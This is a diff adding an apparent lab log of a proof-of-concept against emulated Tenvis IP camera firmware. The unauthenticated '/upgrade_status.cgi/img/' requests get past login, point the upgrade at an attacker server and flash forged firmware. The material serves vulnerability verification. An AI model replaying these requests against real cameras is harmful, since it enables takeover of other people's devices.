@@ -1,0 +1,188 @@
+[11:36:41] QEMU: /usr/bin/qemu-system-mipsel -name B10-04-poc-live -M malta -cpu 24Kf -accel tcg -m 256M -nodefaults -display none -monitor none -no-reboot -serial file:~/FirmwareUpdateAudit/cve_reports/Tenvis/JPT3815W__B10-04/_work/lab/out/poc-live-20261229-113641/console.log -serial file:~/FirmwareUpdateAudit/cve_reports/Tenvis/JPT3815W__B10-04/_work/lab/out/poc-live-20261229-113641/guest.log -kernel ~/datasets/kernels/vmlinux-4.19.0-21-4kc-malta -initrd ~/FirmwareUpdateAudit/cve_reports/Tenvis/JPT3815W__B10-04/_work/lab/b4/guest-live.cpio -append 'console=ttyS0,115200 rdinit=/lab/early loglevel=7 panic=-1' -netdev user,id=lan,restrict=on,ipv6=off,net=192.168.1.0/24,host=192.168.1.1,hostfwd=tcp:127.0.0.1:41531-192.168.1.239:81 -device pcnet,netdev=lan,mac=52:54:00:10:04:01
+[11:36:59] 
+[11:36:59] ### vendor GoAhead is answering after 18 s
+
+[11:36:59] ### GET /  (no credentials)
+[11:36:59] $ GET / HTTP/1.1  (Content-Length: 0)
+[11:36:59] HTTP/1.1 401 Unauthorized
+[11:36:59] Server: IPCamera-Web
+[11:36:59] Date: Tue Dec 29 03:36:59 2026
+[11:36:59] WWW-Authenticate: Basic realm="IPCamera_Web"
+[11:36:59] Pragma: no-cache
+[11:36:59] Cache-Control: no-cache
+[11:36:59] Content-Type: text/html
+[11:36:59] 
+[11:36:59] <html><head><title>Document Error: Unauthorized</title></head>
+[11:36:59] 		<body><h2>Access Error: Unauthorized</h2>
+[11:36:59] 		<p>Access to this document requires a User ID</p></body></html>
+[11:36:59] 
+[11:36:59] 
+
+[11:36:59] ### GET /upgrade_status.cgi?op=set_upgurl  (no credentials: protected path)
+[11:36:59] $ GET /upgrade_status.cgi?op=set_upgurl&upgurl=http://192.168.1.239:8080/forged_ok.bin HTTP/1.1  (Content-Length: 0)
+[11:36:59] HTTP/1.1 401 Unauthorized
+[11:36:59] Server: IPCamera-Web
+[11:36:59] Date: Tue Dec 29 03:36:59 2026
+[11:36:59] WWW-Authenticate: Basic realm="IPCamera_Web"
+[11:36:59] Pragma: no-cache
+[11:36:59] Cache-Control: no-cache
+[11:36:59] Content-Type: text/html
+[11:36:59] 
+[11:36:59] <html><head><title>Document Error: Unauthorized</title></head>
+[11:36:59] 		<body><h2>Access Error: Unauthorized</h2>
+[11:36:59] 		<p>Access to this document requires a User ID</p></body></html>
+[11:36:59] 
+[11:36:59] 
+
+[11:37:00] ### GET /upgrade_status.cgi/img/  (no credentials)
+[11:37:00] $ GET /upgrade_status.cgi/img/ HTTP/1.1  (Content-Length: 0)
+[11:37:00] HTTP/1.1 200 OK
+[11:37:00] Content-type: text/plain
+[11:37:00] Pragma: no-cache
+[11:37:00] Cache-Control: no-cache
+[11:37:00] 
+[11:37:00] var upg_status=0;
+[11:37:00] var upg_pros_all=0;
+[11:37:00] var upg_pros_do=0;
+[11:37:00] var upg_msg='';
+[11:37:00] var upg_live=0;
+[11:37:00] 
+
+[11:37:00] ### GET /upgrade_status.cgi/img/?op=set_upgurl&upgurl=<attacker URL>  (no credentials)
+[11:37:00] $ GET /upgrade_status.cgi/img/?op=set_upgurl&upgurl=http://192.168.1.239:8080/forged_ok.bin HTTP/1.1  (Content-Length: 0)
+[11:37:00] HTTP/1.1 200 OK
+[11:37:00] Content-type: text/plain
+[11:37:00] Pragma: no-cache
+[11:37:00] Cache-Control: no-cache
+[11:37:00] 
+[11:37:00] ok.
+[11:37:00] 
+
+[11:37:00] ### status page again (upg_live=1: upgrade source now the attacker URL)
+[11:37:00] $ GET /upgrade_status.cgi/img/ HTTP/1.1  (Content-Length: 0)
+[11:37:00] HTTP/1.1 200 OK
+[11:37:00] Content-type: text/plain
+[11:37:00] Pragma: no-cache
+[11:37:00] Cache-Control: no-cache
+[11:37:00] 
+[11:37:00] var upg_status=0;
+[11:37:00] var upg_pros_all=0;
+[11:37:00] var upg_pros_do=0;
+[11:37:00] var upg_msg='';
+[11:37:00] var upg_live=1;
+[11:37:00] 
+
+[11:37:00] ### GET /upgrade_status.cgi/img/?op=live_upg&pk=<attacker URL, forged_bad.bin>  (no credentials)
+[11:37:00] $ GET /upgrade_status.cgi/img/?op=live_upg&pk=http://192.168.1.239:8080/forged_bad.bin HTTP/1.1  (Content-Length: 0)
+[11:37:00] HTTP/1.0 302 Redirect
+[11:37:00] Server: IPCamera-Web
+[11:37:00] Date: Tue Dec 29 03:36:59 2026
+[11:37:00] Pragma: no-cache
+[11:37:00] Cache-Control: no-cache
+[11:37:00] Content-Type: text/html
+[11:37:00] Location: http://192.168.1.239/upgrade.asp
+[11:37:00] 
+[11:37:00] <html><head></head><body>
+[11:37:00] 		This document has moved to a new <a href="http://192.168.1.239/upgrade.asp">location</a>.
+[11:37:00] 		Please update your documents to reflect the new location.
+[11:37:00] 		</body></html>
+[11:37:00] 
+[11:37:00] 
+
+[11:37:12] ### status after the pack with the stale CRC16 (negative control)
+[11:37:12] $ GET /upgrade_status.cgi/img/ HTTP/1.1  (Content-Length: 0)
+[11:37:12] HTTP/1.1 200 OK
+[11:37:12] Content-type: text/plain
+[11:37:12] Pragma: no-cache
+[11:37:12] Cache-Control: no-cache
+[11:37:12] 
+[11:37:12] var upg_status=1;
+[11:37:12] var upg_pros_all=3530762;
+[11:37:12] var upg_pros_do=3530762;
+[11:37:12] var upg_msg='Invalid pack file type!';
+[11:37:12] var upg_live=1;
+[11:37:12] 
+
+[11:37:12] ### GET /upgrade_status.cgi/img/?op=live_upg&pk=<attacker URL, forged_ok.bin>  (no credentials)
+[11:37:12] $ GET /upgrade_status.cgi/img/?op=live_upg&pk=http://192.168.1.239:8080/forged_ok.bin HTTP/1.1  (Content-Length: 0)
+[11:37:12] HTTP/1.0 302 Redirect
+[11:37:12] Server: IPCamera-Web
+[11:37:12] Date: Tue Dec 29 03:37:11 2026
+[11:37:12] Pragma: no-cache
+[11:37:12] Cache-Control: no-cache
+[11:37:12] Content-Type: text/html
+[11:37:12] Location: http://192.168.1.239/upgrade.asp
+[11:37:12] 
+[11:37:12] <html><head></head><body>
+[11:37:12] 		This document has moved to a new <a href="http://192.168.1.239/upgrade.asp">location</a>.
+[11:37:12] 		Please update your documents to reflect the new location.
+[11:37:12] 		</body></html>
+[11:37:12] 
+[11:37:12] 
+
+[11:37:15] ### GET /upgrade_status.cgi/img/  (upgrade status page)
+[11:37:15] $ GET /upgrade_status.cgi/img/ HTTP/1.1  (Content-Length: 0)
+[11:37:15] HTTP/1.1 200 OK
+[11:37:15] Content-type: text/plain
+[11:37:15] Pragma: no-cache
+[11:37:15] Cache-Control: no-cache
+[11:37:15] 
+[11:37:15] var upg_status=6;
+[11:37:15] var upg_pros_all=3530752;
+[11:37:15] var upg_pros_do=3530752;
+[11:37:15] var upg_msg='';
+[11:37:15] var upg_live=1;
+[11:37:15] 
+[11:37:15] 
+[11:37:15] ### final upg_status=6 upg_msg=''; waiting 16 s for the guest observer (flash hashes, reboot)
+
+### guest-side observation (second serial port; lab observer and device model)
+[lab] reboot(0x00000000 RB_DISABLE_CADT) intercepted, caller=<init>: the VM stays up
+[watch] observer started (226 --frm 3530762 --expect /dev/mtd/1,917504,9031d1054e6f6b8f768a4e01ee7a5488 --expect /dev/mtd/2,2613248,a6172081253e3b02b9b226858cf5a5c4 --serve /lab/www:192.168.1.239:8080)
+[watch] attacker HTTP server listening on http://192.168.1.239:8080 serving /lab/www
+[watch] attacker HTTP server: connection from 192.168.1.239:52722, request head received after 7 ms: "GET forged_bad.bin HTTP/1.0\r\nHost:192.168.1.239:8080\r\nUser-Agent: IPCamera ESN \r\nAccept: */*\r\nAccept-Encoding: gzip, deflate\r\nConnection:close\r\n\r\n"
+[watch] attacker HTTP server: GET sent in response (3530762 bytes written, 1640 ms after the connection)
+[watch] /var/sys_frm.bin: 3530762 bytes, "IPCM" header at offset 0, md5 of the following 3530762 bytes = 2bed335d3cc3bde503e2729b40d71550
+[watch] /var/sys_frm.bin: 0 bytes of multipart envelope before the header: ""
+[watch] attacker HTTP server: connection from 192.168.1.239:46584, request head received after 7 ms: "GET forged_ok.bin HTTP/1.0\r\nHost:192.168.1.239:8080\r\nUser-Agent: IPCamera ESN \r\nAccept: */*\r\nAccept-Encoding: gzip, deflate\r\nConnection:close\r\n\r\n"
+[watch] attacker HTTP server: GET sent in response (3530762 bytes written, 141 ms after the connection)
+[lab] mtd ioctl MEMGETINFO /dev/mtd/1 size=0xe0000 erasesize=0x10000
+[lab] mtd ioctl MEMGETINFO /dev/mtd/2 size=0x6e0000 erasesize=0x10000
+[lab] mtd ioctl MEMGETINFO /dev/mtd/1 size=0xe0000 erasesize=0x10000
+[lab] mtd ioctl MEMUNLOCK  /dev/mtd/1 start=0x0 length=0xe0000
+[lab] mtd ioctl MEMGETINFO /dev/mtd/1 size=0xe0000 erasesize=0x10000
+[lab] mtd ioctl MEMGETINFO /dev/mtd/2 size=0x6e0000 erasesize=0x10000
+[lab] mtd ioctl MEMUNLOCK  /dev/mtd/2 start=0x0 length=0x6e0000
+[lab] mtd ioctl MEMGETINFO /dev/mtd/2 size=0x6e0000 erasesize=0x10000
+[watch] /dev/mtd/1 file-size=917504: md5 of first 917504 bytes = 9031d1054e6f6b8f768a4e01ee7a5488, expected 9031d1054e6f6b8f768a4e01ee7a5488 -> MATCH
+[watch] /dev/mtd/1 uImage name field @0x20 = "PWNED-JPT3815W-B10-04\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00"
+[watch] /dev/mtd/2 file-size=2621440: md5 of first 2613248 bytes = a6172081253e3b02b9b226858cf5a5c4, expected a6172081253e3b02b9b226858cf5a5c4 -> MATCH
+[watch] /dev/mtd/1 file-size=917504: md5 of first 917504 bytes = 9031d1054e6f6b8f768a4e01ee7a5488, expected 9031d1054e6f6b8f768a4e01ee7a5488 -> MATCH
+[watch] VERIFY /dev/mtd/1 MATCH (re-checked 2100 ms after the write activity stopped)
+[watch] /dev/mtd/2 file-size=2621440: md5 of first 2613248 bytes = a6172081253e3b02b9b226858cf5a5c4, expected a6172081253e3b02b9b226858cf5a5c4 -> MATCH
+[watch] VERIFY /dev/mtd/2 MATCH (re-checked 2100 ms after the write activity stopped)
+[lab] reboot(0x89abcdef RB_ENABLE_CADT) intercepted, caller=<init>: the VM stays up
+[lab] reboot(0x01234567 RB_AUTO_BOOT) intercepted, caller=<init>: the VM stays up
+[lab] MEMERASE calls: /dev/mtd/1 x14, /dev/mtd/2 x40 (expected Kernel 14 + RootFS 40 erase blocks for forged_ok.bin)
+
+### vendor console (stdout/stderr of the vendor daemons, first serial port)
+[vendor console] [lab] stand-in flash /dev/mtd/0..2 (empty regular files, ioctls emulated by labdev.so); /proc/mtd is served from /lab/proc_mtd
+[vendor console] mtd0: 00040000 00010000 "Bootloader"
+[vendor console] mtd1: 000e0000 00010000 "Kernel"
+[vendor console] mtd2: 006e0000 00010000 "RootFS"
+[vendor console] ioctl: Invalid argument
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] Invalid command : set
+[vendor console] webs: Listening for HTTP requests at address 192.168.1.239:81
+[vendor console] rm: cannot remove '/var/sys_frm.bin': No such file or directory
+[vendor console] Packfile CRC Error 0x0  - 0xb3bd
+[vendor console] File len 3530762, Offset 0
+[vendor console] To Reboot ....
+[vendor console] Requesting system reboot
